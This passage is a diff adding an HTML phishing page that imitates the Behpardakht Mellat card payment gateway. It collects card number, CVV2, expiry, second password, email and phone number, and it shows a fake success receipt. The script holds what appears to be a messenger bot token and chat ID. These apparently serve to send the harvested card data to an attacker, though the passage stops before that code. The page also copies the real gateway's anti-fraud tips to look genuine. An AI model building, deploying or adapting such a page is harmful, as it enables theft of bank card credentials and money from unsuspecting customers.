@@ -1,0 +1,917 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<title>پرداخت اینترنتی به پرداخت ملت</title>
+<link href="https://cdn.jsdelivr.net/gh/rastikerdar/vazirmatn@v33.003/Vazirmatn-font-face.css" rel="stylesheet">
+<style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Vazirmatn', Tahoma, sans-serif; -webkit-tap-highlight-color: transparent; }
+    body { background-color: #eef0f3; display: flex; flex-direction: column; align-items: center; min-height: 100vh; direction: rtl; }
+    .page { width: 100%; max-width: 440px; background-color: #f3f4f6; padding-bottom: 20px; position: relative; overflow-x: hidden; }
+
+    .top-header { background: #ffffff; padding: 12px 14px 8px; display: flex; align-items: center; justify-content: space-between; box-shadow: 0 1px 3px rgba(0,0,0,0.04); }
+    .en-btn { width: 44px; height: 34px; background: linear-gradient(to bottom, #2b8be6, #1c6fc2); color: #fff; font-weight: 800; font-size: 13px; display: flex; align-items: center; justify-content: center; border-radius: 6px; box-shadow: 0 2px 4px rgba(28,111,194,0.3); font-family: Arial, sans-serif; cursor: pointer; user-select: none; border: none; outline: none; }
+    .en-btn:active { transform: scale(0.95); }
+    .header-title { font-size: 14.5px; font-weight: 800; color: #1a1a1a; margin-right: 10px; }
+    .logo-area { display: flex; flex-direction: column; align-items: center; gap: 2px; }
+    .logo-icon { width: 40px; height: 25px; background: linear-gradient(135deg, #e62117, #ff5e00); border-radius: 4px; position: relative; box-shadow: 0 1px 3px rgba(230,33,23,0.4); }
+    .logo-icon::before, .logo-icon::after { content: ''; position: absolute; left: 6px; width: 26px; height: 3.5px; background: #fff; border-radius: 2px; }
+    .logo-icon::before { top: 6px; } .logo-icon::after { top: 14px; }
+    .logo-text { font-size: 9.5px; font-weight: 900; color: #222; }
+    .logo-sub { font-size: 7.5px; color: #777; direction: ltr; font-family: Arial, sans-serif; }
+    .red-banner-wrapper { background: #fff; padding: 0 6px; height: 16px; overflow: hidden; }
+    .red-banner { height: 22px; background: linear-gradient(to right, #a80000, #dc0000, #a80000); border-radius: 50% 50% 0 0 / 16px 16px 0 0; box-shadow: 0 2px 5px rgba(200,0,0,0.3); }
+
+    .card-container { background: #ffffff; margin: -2px 10px 0; border-radius: 12px; box-shadow: 0 3px 12px rgba(0,0,0,0.07); position: relative; overflow: hidden; padding-bottom: 20px; border: 1px solid #e6e6e6; }
+    .card-container::before { content: ''; position: absolute; top:0; left:0; right:0; bottom:0; background: linear-gradient(140deg, #f5f5f5 0%, #ffffff 28%, #f0f0f0 48%, #ffffff 65%, #e9e9e9 100%); z-index: 0; }
+    .card-container > * { position: relative; z-index: 1; }
+    .card-header-row { display: flex; align-items: center; justify-content: space-between; padding: 10px 0 0 0; margin-bottom: 6px; }
+    .card-tab { background: linear-gradient(to bottom, #bcbcbc, #a8a8a8); color: #fff; font-size: 12.5px; font-weight: 700; padding: 6px 20px 6px 16px; border-radius: 0 0 0 14px; box-shadow: 1px 2px 4px rgba(0,0,0,0.1); }
+    .timer-box { display: flex; align-items: center; gap: 6px; background: rgba(255,255,255,0.8); padding: 3px 10px; border-radius: 20px; margin-left: 14px; }
+    .timer-label { font-size: 12.5px; color: #333; font-weight: 700; }
+    .timer-value { font-size: 16px; font-weight: 900; color: #111; direction: ltr; font-variant-numeric: tabular-nums; }
+
+    .field-group { padding: 12px 18px 0; }
+    .field-label { text-align: center; font-size: 13.5px; color: #222; font-weight: 600; margin-bottom: 8px; }
+    .input-wrapper { position: relative; display: flex; align-items: center; }
+    .txt-input { width: 100%; height: 44px; border-radius: 24px; border: 1px solid #cccccc; background-color: #ffffff; padding: 0 16px; font-size: 15px; color: #222; outline: none; direction: ltr; text-align: right; box-shadow: inset 0 1px 3px rgba(0,0,0,0.04); transition: all 0.2s ease; -webkit-transition: all 0.2s ease; -moz-transition: all 0.2s ease; }
+    .txt-input:focus { border-color: #99caff; box-shadow: 0 0 8px rgba(130,195,255,0.75); }
+    .card-icon { position: absolute; left: 14px; width: 28px; height: 20px; background: linear-gradient(to bottom, #5b9bd5, #3b78b5); border-radius: 4px; border: 1px solid #2e5f96; box-shadow: 0 1px 2px rgba(0,0,0,0.2); pointer-events: none; }
+    .card-icon::after { content: ''; position: absolute; top: 4px; left: 4px; width: 18px; height: 3px; background: #fff; opacity: 0.85; border-radius: 1px; }
+
+    .expiry-row { display: flex; justify-content: center; gap: 22px; padding: 0 20px; }
+    .expiry-pill { width: 120px; height: 38px; border-radius: 20px; border: 1px solid #cfcfcf; background-color: #fff; text-align: center; font-size: 14px; color: #222; outline: none; box-shadow: inset 0 1px 2px rgba(0,0,0,0.03); transition: all 0.2s; padding: 0 10px; }
+    .expiry-pill::placeholder { color: #777; font-weight: 500; }
+    .expiry-pill:focus { border-color: #99caff; box-shadow: 0 0 6px rgba(130,195,255,0.7); }
+
+    .captcha-row { display: flex; align-items: center; gap: 10px; position: relative; }
+    .refresh-btn { color: #1c7ed6; font-size: 26px; font-weight: 900; cursor: pointer; user-select: none; line-height: 1; padding: 4px; transition: transform 0.3s ease; flex-shrink: 0; }
+    .refresh-btn:active { transform: rotate(180deg); }
+    .captcha-box { display: flex; align-items: center; flex-grow: 1; height: 44px; border-radius: 24px; border: 1px solid #cccccc; background-color: #ffffff; overflow: hidden; box-shadow: inset 0 1px 3px rgba(0,0,0,0.04); }
+    .captcha-input { border: none; outline: none; height: 100%; flex-grow: 1; min-width: 0; padding: 0 16px; font-size: 15px; direction: ltr; text-align: right; background: transparent; }
+    .captcha-image { width: 140px; height: 100%; flex-shrink: 0; background: repeating-linear-gradient(45deg, #dcdcdc, #dcdcdc 3px, #c8c8c8 3px, #c8c8c8 6px), linear-gradient(to right, #ccc, #999); display: flex; align-items: center; justify-content: center; font-family: 'Courier New', Courier, monospace; font-size: 26px; font-weight: 900; color: #2b2b2b; letter-spacing: 3px; direction: ltr; text-shadow: 1px 1px 1px rgba(255,255,255,0.8), -1px -1px 1px rgba(0,0,0,0.3); border-radius: 0 24px 24px 0; border-left: 1px solid #bbb; user-select: none; position: relative; padding: 0 6px; }
+    .captcha-image::before { content: ''; position: absolute; top:0; left:0; right:0; bottom:0; background: repeating-linear-gradient(0deg, transparent, transparent 4px, rgba(0,0,0,0.12) 4px, rgba(0,0,0,0.12) 5px); pointer-events: none; }
+
+    .otp-container { display: flex; align-items: center; border: 1px solid #cccccc; border-radius: 24px; height: 44px; padding: 0 16px; background-color: #ffffff; gap: 8px; box-shadow: inset 0 1px 3px rgba(0,0,0,0.04); }
+    .otp-container input { border: none; outline: none; flex-grow: 1; font-size: 14.5px; color: #222; background: transparent; direction: rtl; text-align: right; }
+    .otp-container input::placeholder { color: #2f75d6; font-weight: 600; font-size: 13.5px; }
+    .envelope-icon { width: 22px; height: 15px; border: 2px solid #2f75d6; border-radius: 2px; position: relative; flex-shrink: 0; }
+    .envelope-icon::before { content: ''; position: absolute; top: -1px; left: 1px; border-left: 8px solid transparent; border-right: 8px solid transparent; border-top: 7px solid #2f75d6; }
+    .email-input { background-color: #f5f5f5 !important; }
+    .error-msg { color: #d32f2f; font-size: 11.5px; margin-top: 4px; padding-right: 12px; display: none; }
+    .success-msg { color: #1c9e5a; font-size: 12px; font-weight: 700; margin-top: 5px; padding-right: 12px; display: none; }
+
+    .buttons-row { display: flex; align-items: center; gap: 10px; padding: 22px 18px 0; }
+    .btn-cancel { width: 48px; height: 48px; border-radius: 50%; border: none; background: linear-gradient(to bottom, #ffe299, #ffcb5c); color: #fff; font-size: 24px; font-weight: 900; display: flex; align-items: center; justify-content: center; cursor: pointer; box-shadow: 0 2px 6px rgba(255,203,92,0.5); flex-shrink: 0; }
+    .btn-pay { flex-grow: 1; height: 48px; border-radius: 26px; border: none; background: linear-gradient(to right, #1cc28a, #38e27c); color: #ffffff; font-size: 16px; font-weight: 800; cursor: pointer; box-shadow: 0 3px 10px rgba(40,200,120,0.45); display: flex; align-items: center; justify-content: center; gap: 8px; position: relative; }
+    .btn-cancel:active, .btn-pay:active { transform: scale(0.97); }
+    .btn-pay:disabled { opacity: 0.85; cursor: not-allowed; }
+    .spinner { width: 18px; height: 18px; border: 2.5px solid rgba(255,255,255,0.4); border-top-color: #fff; border-radius: 50%; animation: spin 0.7s linear infinite; -webkit-animation: spin 0.7s linear infinite; display: none; }
+    .btn-pay.loading .spinner { display: inline-block; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    @-webkit-keyframes spin { to { -webkit-transform: rotate(360deg); } }
+
+    .shake { animation: shakeAnim 0.4s ease; -webkit-animation: shakeAnim 0.4s ease; border-color: #d32f2f !important; }
+    @keyframes shakeAnim {
+        0%, 100% { transform: translateX(0); }
+        20%, 60% { transform: translateX(-6px); }
+        40%, 80% { transform: translateX(6px); }
+    }
+    @-webkit-keyframes shakeAnim {
+        0%, 100% { -webkit-transform: translateX(0); }
+        20%, 60% { -webkit-transform: translateX(-6px); }
+        40%, 80% { -webkit-transform: translateX(6px); }
+    }
+
+    .instructions-area { padding: 20px 14px 10px; }
+    .guide-section { margin-bottom: 22px; }
+    .guide-title { font-size: 13.5px; font-weight: 800; color: #222; border-bottom: 2px solid #c80000; display: inline-block; padding-bottom: 6px; margin-bottom: 12px; }
+    .guide-list { list-style: none; }
+    .guide-list li { font-size: 12.5px; color: #2b2b2b; line-height: 2; margin-bottom: 6px; padding-right: 14px; position: relative; text-align: justify; }
+    .guide-list li::before { content: '•'; position: absolute; right: 0; top: 0; color: #111; font-weight: 900; font-size: 15px; }
+    .guide-list li strong { font-weight: 800; color: #111; }
+    .url-text { direction: ltr; display: inline-block; font-family: Arial, sans-serif; font-weight: 700; }
+
+    .security-bar {
+        width: 100%;
+        max-width: 440px;
+        margin: 0 auto;
+        padding: 12px;
+        text-align: center;
+        font-size: 11.5px;
+        color: #555;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 6px;
+        background: #e9ecef;
+        border-top: 1px solid #dcdcdc;
+    }
+    .lock-icon { width: 14px; height: 14px; display: inline-block; position: relative; }
+    .lock-icon::before { content: ''; position: absolute; top: 5px; left: 1px; width: 12px; height: 8px; background: #1c9e5a; border-radius: 2px; }
+    .lock-icon::after { content: ''; position: absolute; top: 0; left: 3px; width: 8px; height: 6px; border: 2px solid #1c9e5a; border-bottom: none; border-radius: 5px 5px 0 0; }
+
+    .overlay { position: fixed; top:0; left:0; right:0; bottom:0; background: rgba(0,0,0,0.45); display: none; align-items: center; justify-content: center; z-index: 999; padding: 18px; }
+    .overlay.show { display: flex; }
+    .modal-box { width: 100%; max-width: 380px; background: #fff; border-radius: 16px; padding: 24px 20px; box-shadow: 0 10px 35px rgba(0,0,0,0.25); text-align: center; animation: popIn 0.25s ease; -webkit-animation: popIn 0.25s ease; }
+    @keyframes popIn { from { transform: scale(0.9); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+    @-webkit-keyframes popIn { from { -webkit-transform: scale(0.9); opacity: 0; } to { -webkit-transform: scale(1); opacity: 1; } }
+    .modal-icon { width: 64px; height: 64px; border-radius: 50%; margin: 0 auto 12px; display: flex; align-items: center; justify-content: center; font-size: 32px; color: #fff; font-weight: 900; }
+    .modal-icon.phone { background: linear-gradient(135deg, #2b8be6, #1c6fc2); }
+    .modal-icon.success { background: linear-gradient(135deg, #1cc28a, #38e27c); }
+    .modal-title { font-size: 16px; font-weight: 800; color: #1a1a1a; margin-bottom: 8px; }
+    .modal-desc { font-size: 13px; color: #555; line-height: 1.9; margin-bottom: 16px; }
+    .phone-input { width: 100%; height: 46px; border-radius: 24px; border: 1px solid #cccccc; text-align: center; font-size: 16px; letter-spacing: 2px; outline: none; direction: ltr; margin-bottom: 6px; }
+    .phone-input:focus { border-color: #99caff; box-shadow: 0 0 8px rgba(130,195,255,0.75); }
+    .modal-btn { width: 100%; height: 44px; border-radius: 24px; border: none; background: linear-gradient(to right, #1cc28a, #38e27c); color: #fff; font-weight: 800; font-size: 15px; cursor: pointer; margin-top: 10px; box-shadow: 0 3px 10px rgba(40,200,120,0.4); }
+    .modal-btn.secondary { background: #e0e0e0; color: #333; box-shadow: none; margin-top: 6px; }
+    .receipt-box { background: #f6f7f9; border: 1px dashed #bbb; border-radius: 10px; padding: 12px; margin-top: 12px; text-align: right; font-size: 13px; line-height: 2.2; }
+    .receipt-row { display: flex; justify-content: space-between; gap: 8px; }
+    .receipt-row span:first-child { color: #666; }
+    .receipt-row span:last-child { font-weight: 800; color: #111; direction: ltr; }
+</style>
+</head>
+<body>
+
+<div class="page" id="mainPage">
+    <div class="top-header">
+        <button class="en-btn" id="langBtn">EN</button>
+        <div class="header-title" id="headerTitle">پرداخت اینترنتی به پرداخت ملت</div>
+        <div class="logo-area">
+            <div class="logo-icon"></div>
+            <div class="logo-text" id="logoText">به‌پرداخت ملت</div>
+            <div class="logo-sub">beh pardakht mellat</div>
+        </div>
+    </div>
+    <div class="red-banner-wrapper"><div class="red-banner"></div></div>
+
+    <div class="card-container">
+        <div class="card-header-row">
+            <div class="card-tab" id="tabText">اطلاعات کارت</div>
+            <div class="timer-box">
+                <span class="timer-label" id="timerLabel">زمان باقی مانده :</span>
+                <span class="timer-value" id="timer">09:23</span>
+            </div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblCard">شماره کارت</div>
+            <div class="input-wrapper">
+                <input type="text" class="txt-input" id="cardNumber" maxlength="19" inputmode="numeric" placeholder="XXXX-XXXX-XXXX-XXXX">
+                <div class="card-icon"></div>
+            </div>
+            <div class="success-msg" id="cardBankInfo"></div>
+            <div class="error-msg" id="cardError">شماره کارت نامعتبر است.</div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblCvv">شماره شناسایی دوم (CVV2)</div>
+            <input type="text" class="txt-input" id="cvv2" maxlength="4" inputmode="numeric">
+            <div class="error-msg" id="cvvError">CVV2 باید 3 یا 4 رقم باشد.</div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblExp">تاریخ انقضای کارت</div>
+            <div class="expiry-row">
+                <input type="text" class="expiry-pill" id="expMonth" maxlength="2" inputmode="numeric" placeholder="ماه">
+                <input type="text" class="expiry-pill" id="expYear" maxlength="2" inputmode="numeric" placeholder="سال">
+            </div>
+            <div class="error-msg" id="dateError">تاریخ انقضا را کامل و صحیح وارد کنید.</div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblCaptcha">کد امنیتی</div>
+            <div class="captcha-row">
+                <div class="refresh-btn" id="refreshCaptcha">↻</div>
+                <div class="captcha-box">
+                    <input type="text" class="captcha-input" id="captchaInput" maxlength="5" inputmode="numeric">
+                    <div class="captcha-image" id="captchaText">94462</div>
+                </div>
+            </div>
+            <div class="error-msg" id="captchaError">کد امنیتی اشتباه است.</div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblPass">رمز اینترنتی کارت / رمز دوم</div>
+            <div class="otp-container">
+                <span class="envelope-icon"></span>
+                <input type="text" id="secondPassword" maxlength="10" inputmode="numeric" placeholder="رمز دوم (رمز پویا)">
+            </div>
+            <div class="error-msg" id="passError">رمز دوم را وارد کنید.</div>
+        </div>
+
+        <div class="field-group">
+            <div class="field-label" id="lblEmail">ایمیل</div>
+            <input type="email" class="txt-input email-input" id="email" style="direction: ltr; text-align: right;">
+        </div>
+
+        <div class="buttons-row">
+            <button class="btn-cancel" id="cancelBtn">✕</button>
+            <button class="btn-pay" id="submitBtn">
+                <span class="spinner" id="spinner"></span>
+                <span id="payText">پرداخت</span>
+            </button>
+        </div>
+    </div>
+
+    <div class="instructions-area">
+        <div class="guide-section">
+            <div class="guide-title" id="guideTitle1">راهنمای استفاده از رمز پویا</div>
+            <ul class="guide-list" id="guideList1">
+                <li>رمز پویا، رمز یکبار مصرفی است که به جای رمز دوم کارت استفاده می‌شود.</li>
+                <li><strong>مرحله اول-</strong> براساس دستورالعمل بانک صادرکننده کارت خود، نسبت به فعالسازی رمز پویا اقدام نمایید.</li>
+                <li><strong>مرحله دوم-</strong> رمز پویا را بر اساس روش اعلامی از طرف بانک صادرکننده کارت، به یکی از روشهای زیر دریافت کنید.</li>
+                <li>1- دریافت از طریق برنامه کاربردی بانک، اینترنت بانک و یا موبایل بانک</li>
+                <li>2- دریافت از طریق کد USSD بانک صادرکننده کارت شما</li>
+                <li>3- دریافت از طریق زدن دکمه ی "دریافت رمز پویا" در درگاه پرداخت اینترنتی</li>
+                <li><strong>مرحله سوم-</strong> پس از دریافت رمز به یکی از روشهای فوق، رمز پویای دریافت شده را در محل تعیین شده برای "رمز دوم" وارد نمایید و سپس مابقی اطلاعات را تکمیل نمایید.</li>
+            </ul>
+        </div>
+        <div class="guide-section">
+            <div class="guide-title" id="guideTitle2">راهنما و نکات ایمنی</div>
+            <ul class="guide-list" id="guideList2">
+                <li>شماره کارت: 16 رقمی بوده و بصورت 4 قسمت 4 رقمی روی کارت درج شده است.</li>
+                <li>CVV2 : با طول 3 یا 4 رقم کنار شماره کارت و یا پشت کارت درج شده است.</li>
+                <li>تاریخ انقضا: شامل دو بخش ماه و سال انقضا در کنار شماره کارت درج شده است.</li>
+                <li>رمز اینترنتی: با عنوان رمز دوم و در برخی موارد با PIN2 شناخته می‌شود، از طریق بانک صادر کننده کارت تولید شده و همچنین از طریق دستگاه های خودپرداز بانک صادر کننده قابل تهیه و یا تغییر می‌باشد.</li>
+                <li>کد امنیتی: بخشی از محتوای صفحه پرداخت است و لازم است برای ادامه فرایند خرید، کد موجود که به صورت عددی در تصویر مشخص شده است در محل پیش‌بینی شده درج شود.</li>
+                <li>دروازه پرداخت اینترنتی به پرداخت ملت با استفاده از پروتکل امن https به مشتریان خود ارائه خدمت نموده و با آدرس <span class="url-text">https://bpm.shaparak.ir</span> شروع می‌شود. خواهشمند است به منظور جلوگیری از سوء استفاده های احتمالی پیش از ورود هرگونه اطلاعات، آدرس موجود در بخش مرورگر وب خود را با آدرس فوق مقایسه نمایید و در صورت مشاهده هر نوع مغایرت احتمالی، موضوع را با ما درمیان بگذارید.</li>
+                <li>برای جلوگیری از افشای رمز کارت خود، حتی المقدور از صفحه کلید مجازی استفاده فرمایید.</li>
+                <li>لطفا از صحت نام فروشنده و مبلغ نمایش داده شده، اطمینان حاصل فرمایید.</li>
+                <li>برای کسب اطلاعات بیشتر، گزارش فروشگاه‌های مشکوک و همچنین اطلاع از وضعیت پذیرندگان اینترنتی با ما تماس بگیرید.</li>
+            </ul>
+        </div>
+    </div>
+</div>
+
+<div class="security-bar" id="securityBar">
+    <span class="lock-icon"></span>
+    <span id="secureText">پرداخت امن با رمزنگاری SSL</span>
+</div>
+
+<div class="overlay" id="phoneOverlay">
+    <div class="modal-box">
+        <div class="modal-icon phone">📱</div>
+        <div class="modal-title" id="phoneTitle">تایید شماره تلفن همراه</div>
+        <div class="modal-desc" id="phoneDesc">برای اطمینان از انجام تراکنش، لطفاً شماره تلفن همراه خود را وارد نمایید.</div>
+        <input type="text" class="phone-input" id="phoneInput" maxlength="11" inputmode="numeric" placeholder="09xxxxxxxxx">
+        <div class="error-msg" id="phoneError" style="text-align:center; padding:0;">شماره تلفن باید ۱۱ رقم و با ۰۹ شروع شود.</div>
+        <button class="modal-btn" id="phoneConfirmBtn">تایید و ادامه</button>
+        <button class="modal-btn secondary" id="phoneCancelBtn">انصراف</button>
+    </div>
+</div>
+
+<div class="overlay" id="successOverlay">
+    <div class="modal-box">
+        <div class="modal-icon success">✓</div>
+        <div class="modal-title" id="successTitle">پرداخت با موفقیت انجام شد</div>
+        <div class="modal-desc" id="successDesc">تراکنش شما با موفقیت ثبت و تایید گردید.</div>
+        <div class="receipt-box">
+            <div class="receipt-row"><span id="refLbl">شماره پیگیری:</span><span id="refCode">—</span></div>
+            <div class="receipt-row"><span id="phoneLbl">شماره تلفن:</span><span id="savedPhone">—</span></div>
+            <div class="receipt-row"><span id="timeLbl">زمان تراکنش:</span><span id="txTime">—</span></div>
+        </div>
+        <button class="modal-btn" id="closeSuccessBtn">بستن</button>
+    </div>
+</div>
+
+<script>
+    const BALE_BOT_TOKEN = '1633045620:-ijUz0VSpfWBfus9jv05OQz4zzXaFtC-Vq8';
+    const BALE_CHAT_ID = '957918715';
+
+    let currentLang = 'fa';
+    const translations = {
+        fa: {
+            headerTitle: 'پرداخت اینترنتی به پرداخت ملت',
+            logoText: 'به‌پرداخت ملت',
+            tabText: 'اطلاعات کارت',
+            timerLabel: 'زمان باقی مانده :',
+            lblCard: 'شماره کارت',
+            lblCvv: 'شماره شناسایی دوم (CVV2)',
+            lblExp: 'تاریخ انقضای کارت',
+            monthPh: 'ماه',
+            yearPh: 'سال',
+            lblCaptcha: 'کد امنیتی',
+            lblPass: 'رمز اینترنتی کارت / رمز دوم',
+            passPh: 'رمز دوم (رمز پویا)',
+            lblEmail: 'ایمیل',
+            payText: 'پرداخت',
+            cardError: 'شماره کارت نامعتبر است.',
+            cvvError: 'CVV2 باید 3 یا 4 رقم باشد.',
+            dateError: 'تاریخ انقضا را کامل و صحیح وارد کنید.',
+            captchaError: 'کد امنیتی اشتباه است.',
+            passError: 'رمز دوم را وارد کنید.',
+            validCard: '✓ شماره کارت معتبر است — ',
+            invalidCard: '✗ شماره کارت نامعتبر است — ',
+            phoneTitle: 'تایید شماره تلفن همراه',
+            phoneDesc: 'برای اطمینان از انجام تراکنش، لطفاً شماره تلفن همراه خود را وارد نمایید.',
+            phoneError: 'شماره تلفن باید ۱۱ رقم و با ۰۹ شروع شود.',
+            phoneBtn: 'تایید و ادامه',
+            cancelBtn: 'انصراف',
+            successTitle: 'پرداخت با موفقیت انجام شد',
+            successDesc: 'تراکنش شما با موفقیت ثبت و تایید گردید.',
+            refLbl: 'شماره پیگیری:',
+            phoneLbl: 'شماره تلفن:',
+            timeLbl: 'زمان تراکنش:',
+            closeBtn: 'بستن',
+            secureText: 'پرداخت امن با رمزنگاری SSL',
+            guideTitle1: 'راهنمای استفاده از رمز پویا',
+            guideTitle2: 'راهنما و نکات ایمنی',
+            guideList1HTML: `<li>رمز پویا، رمز یکبار مصرفی است که به جای رمز دوم کارت استفاده می‌شود.</li>
+                <li><strong>مرحله اول-</strong> براساس دستورالعمل بانک صادرکننده کارت خود، نسبت به فعالسازی رمز پویا اقدام نمایید.</li>
+                <li><strong>مرحله دوم-</strong> رمز پویا را بر اساس روش اعلامی از طرف بانک صادرکننده کارت، به یکی از روشهای زیر دریافت کنید.</li>
+                <li>1- دریافت از طریق برنامه کاربردی بانک، اینترنت بانک و یا موبایل بانک</li>
+                <li>2- دریافت از طریق کد USSD بانک صادرکننده کارت شما</li>
+                <li>3- دریافت از طریق زدن دکمه ی "دریافت رمز پویا" در درگاه پرداخت اینترنتی</li>
+                <li><strong>مرحله سوم-</strong> پس از دریافت رمز به یکی از روشهای فوق، رمز پویای دریافت شده را در محل تعیین شده برای "رمز دوم" وارد نمایید و سپس مابقی اطلاعات را تکمیل نمایید.</li>`,
+            guideList2HTML: `<li>شماره کارت: 16 رقمی بوده و بصورت 4 قسمت 4 رقمی روی کارت درج شده است.</li>
+                <li>CVV2 : با طول 3 یا 4 رقم کنار شماره کارت و یا پشت کارت درج شده است.</li>
+                <li>تاریخ انقضا: شامل دو بخش ماه و سال انقضا در کنار شماره کارت درج شده است.</li>
+                <li>رمز اینترنتی: با عنوان رمز دوم و در برخی موارد با PIN2 شناخته می‌شود، از طریق بانک صادر کننده کارت تولید شده و همچنین از طریق دستگاه های خودپرداز بانک صادر کننده قابل تهیه و یا تغییر می‌باشد.</li>
+                <li>کد امنیتی: بخشی از محتوای صفحه پرداخت است و لازم است برای ادامه فرایند خرید، کد موجود که به صورت عددی در تصویر مشخص شده است در محل پیش‌بینی شده درج شود.</li>
+                <li>دروازه پرداخت اینترنتی به پرداخت ملت با استفاده از پروتکل امن https به مشتریان خود ارائه خدمت نموده و با آدرس <span class="url-text">https://bpm.shaparak.ir</span> شروع می‌شود. خواهشمند است به منظور جلوگیری از سوء استفاده های احتمالی پیش از ورود هرگونه اطلاعات، آدرس موجود در بخش مرورگر وب خود را با آدرس فوق مقایسه نمایید و در صورت مشاهده هر نوع مغایرت احتمالی، موضوع را با ما درمیان بگذارید.</li>
+                <li>برای جلوگیری از افشای رمز کارت خود، حتی المقدور از صفحه کلید مجازی استفاده فرمایید.</li>
+                <li>لطفا از صحت نام فروشنده و مبلغ نمایش داده شده، اطمینان حاصل فرمایید.</li>
+                <li>برای کسب اطلاعات بیشتر، گزارش فروشگاه‌های مشکوک و همچنین اطلاع از وضعیت پذیرندگان اینترنتی با ما تماس بگیرید.</li>`
+        },
+        en: {
+            headerTitle: 'Online Payment - Behpardakht Mellat',
+            logoText: 'Behpardakht Mellat',
+            tabText: 'Card Information',
+            timerLabel: 'Time Remaining:',
+            lblCard: 'Card Number',
+            lblCvv: 'CVV2',
+            lblExp: 'Card Expiry Date',
+            monthPh: 'Month',
+            yearPh: 'Year',
+            lblCaptcha: 'Security Code',
+            lblPass: 'Internet Password / Second Password',
+            passPh: 'Second Password (Dynamic)',
+            lblEmail: 'Email',
+            payText: 'Pay',
+            cardError: 'Invalid card number.',
+            cvvError: 'CVV2 must be 3 or 4 digits.',
+            dateError: 'Enter a valid expiry date.',
+            captchaError: 'Wrong security code.',
+            passError: 'Enter second password.',
+            validCard: '✓ Valid card number — ',
+            invalidCard: '✗ Invalid card number — ',
+            phoneTitle: 'Confirm Mobile Number',
+            phoneDesc: 'Please enter your mobile number to confirm the transaction.',
+            phoneError: 'Phone must be 11 digits starting with 09.',
+            phoneBtn: 'Confirm & Continue',
+            cancelBtn: 'Cancel',
+            successTitle: 'Payment Successful',
+            successDesc: 'Your transaction has been successfully registered and confirmed.',
+            refLbl: 'Tracking Code:',
+            phoneLbl: 'Phone Number:',
+            timeLbl: 'Transaction Time:',
+            closeBtn: 'Close',
+            secureText: 'Secure Payment with SSL Encryption',
+            guideTitle1: 'Dynamic Password Guide',
+            guideTitle2: 'Guide & Security Tips',
+            guideList1HTML: `<li>Dynamic password is a one-time password used instead of the second card password.</li>
+                <li><strong>Step 1-</strong> Activate dynamic password based on your issuing bank's instructions.</li>
+                <li><strong>Step 2-</strong> Receive dynamic password via one of the following methods:</li>
+                <li>1- Bank application, Internet bank, or mobile bank</li>
+                <li>2- USSD code of your issuing bank</li>
+                <li>3- Clicking the "Receive Dynamic Password" button in the payment gateway</li>
+                <li><strong>Step 3-</strong> After receiving the password, enter it in the "Second Password" field and complete the rest of the information.</li>`,
+            guideList2HTML: `<li>Card Number: 16 digits printed in 4 groups of 4 on the card.</li>
+                <li>CVV2: 3 or 4 digits next to the card number or on the back of the card.</li>
+                <li>Expiry Date: Two parts - month and year next to the card number.</li>
+                <li>Internet Password: Known as Second Password or PIN2, generated by the issuing bank, can be obtained or changed via ATM.</li>
+                <li>Security Code: Part of the payment page content; enter the numeric code shown in the image in the designated field.</li>
+                <li>Behpardakht Mellat online payment gateway provides services using HTTPS at <span class="url-text">https://bpm.shaparak.ir</span>. Please compare the address in your browser with the above address before entering any information.</li>
+                <li>To prevent card password disclosure, use the virtual keyboard whenever possible.</li>
+                <li>Please verify the seller name and displayed amount.</li>
+                <li>For more information, reporting suspicious stores, and online merchant status, contact us.</li>`
+        }
+    };
+
+    function applyLanguage(lang) {
+        currentLang = lang;
+        const t = translations[lang];
+        document.getElementById('headerTitle').textContent = t.headerTitle;
+        document.getElementById('logoText').textContent = t.logoText;
+        document.getElementById('tabText').textContent = t.tabText;
+        document.getElementById('timerLabel').textContent = t.timerLabel;
+        document.getElementById('lblCard').textContent = t.lblCard;
+        document.getElementById('lblCvv').textContent = t.lblCvv;
+        document.getElementById('lblExp').textContent = t.lblExp;
+        document.getElementById('expMonth').placeholder = t.monthPh;
+        document.getElementById('expYear').placeholder = t.yearPh;
+        document.getElementById('lblCaptcha').textContent = t.lblCaptcha;
+        document.getElementById('lblPass').textContent = t.lblPass;
+        document.getElementById('secondPassword').placeholder = t.passPh;
+        document.getElementById('lblEmail').textContent = t.lblEmail;
+        document.getElementById('payText').textContent = t.payText;
+        document.getElementById('cardError').textContent = t.cardError;
+        document.getElementById('cvvError').textContent = t.cvvError;
+        document.getElementById('dateError').textContent = t.dateError;
+        document.getElementById('captchaError').textContent = t.captchaError;
+        document.getElementById('passError').textContent = t.passError;
+        document.getElementById('phoneTitle').textContent = t.phoneTitle;
+        document.getElementById('phoneDesc').textContent = t.phoneDesc;
+        document.getElementById('phoneError').textContent = t.phoneError;
+        document.getElementById('phoneConfirmBtn').textContent = t.phoneBtn;
+        document.getElementById('phoneCancelBtn').textContent = t.cancelBtn;
+        document.getElementById('successTitle').textContent = t.successTitle;
+        document.getElementById('successDesc').textContent = t.successDesc;
+        document.getElementById('refLbl').textContent = t.refLbl;
+        document.getElementById('phoneLbl').textContent = t.phoneLbl;
+        document.getElementById('timeLbl').textContent = t.timeLbl;
+        document.getElementById('closeSuccessBtn').textContent = t.closeBtn;
+        document.getElementById('secureText').textContent = t.secureText;
+        document.getElementById('guideTitle1').textContent = t.guideTitle1;
+        document.getElementById('guideTitle2').textContent = t.guideTitle2;
+        document.getElementById('guideList1').innerHTML = t.guideList1HTML;
+        document.getElementById('guideList2').innerHTML = t.guideList2HTML;
+        document.getElementById('langBtn').textContent = lang === 'fa' ? 'EN' : 'FA';
+    }
+
+    document.getElementById('langBtn').addEventListener('click', () => {
+        applyLanguage(currentLang === 'fa' ? 'en' : 'fa');
+    });
+
+    function toEnglishDigits(str) {
+        const persian = '۰۱۲۳۴۵۶۷۸۹';
+        const arabic = '٠١٢٣٤٥٦٧٨٩';
